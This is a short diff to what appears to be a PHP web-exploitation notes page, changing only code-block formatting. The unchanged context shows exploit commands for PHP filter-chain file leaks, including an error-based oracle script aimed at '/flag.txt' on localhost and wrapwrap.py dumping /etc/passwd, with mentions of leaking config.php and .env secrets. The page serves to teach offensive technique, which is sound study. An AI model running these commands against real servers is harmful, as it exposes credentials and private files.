@@ -321,7 +321,7 @@ Exploit the vulnerability easily by passing your request via the CLI
 
 In a real-world scenario, this could be used to potentially leak secret keys or passwords stored in files like `config.php` or `.env`. Another thing to keep in mind is that the error-based method might not work if a server treats warnings as errors. In such cases, you can use the alternative _timing attack_ built-in because these high-memory operations take more time to exponentially grown than others.
 
-<pre class="language-shell-session" data-overflow="wrap"><code class="lang-shell-session"><strong>$ python3 filters_chain_oracle_exploit.py --verb POST --target http://localhost:8000 --file '/flag.txt' --parameter 'file'
+<pre class="language-shellscript" data-overflow="wrap"><code class="lang-shellscript"><strong>$ python3 filters_chain_oracle_exploit.py --verb POST --target http://localhost:8000 --file '/flag.txt' --parameter 'file'
 </strong>[*] The following URL is targeted : http://localhost:8000
 [*] The following local file is leaked : /test
 [*] Running GET requests
@@ -356,7 +356,7 @@ Generate a filter chain for arbitrary prefixes and suffixes ([blog post](https:/
 
 With the techniques outlined in the blog post, it can add characters to the front of the file's content, as well as to the end. The content itself will remain in the center, allowing a simple format like JSON or XML to drag it along to a response that the attacker can see. Then it becomes possible to leak big chunks of a file with a single request, instead of single bits with many requests like in the [#reading-files-from-error-based-oracle](php.md#reading-files-from-error-based-oracle "mention") section.&#x20;
 
-<pre class="language-shell-session"><code class="lang-shell-session">$ ./wrapwrap.py &#x3C;path> &#x3C;prefix> &#x3C;suffix> &#x3C;nb_bytes>
+<pre class="language-shellscript"><code class="lang-shellscript">$ ./wrapwrap.py &#x3C;path> &#x3C;prefix> &#x3C;suffix> &#x3C;nb_bytes>
 <strong>$ ./wrapwrap.py /etc/passwd '{"message":"' '"}' 1000
 </strong>[*] Dumping 1008 bytes from /etc/passwd.
 [+] Wrote filter chain to chain.txt (size=705031).
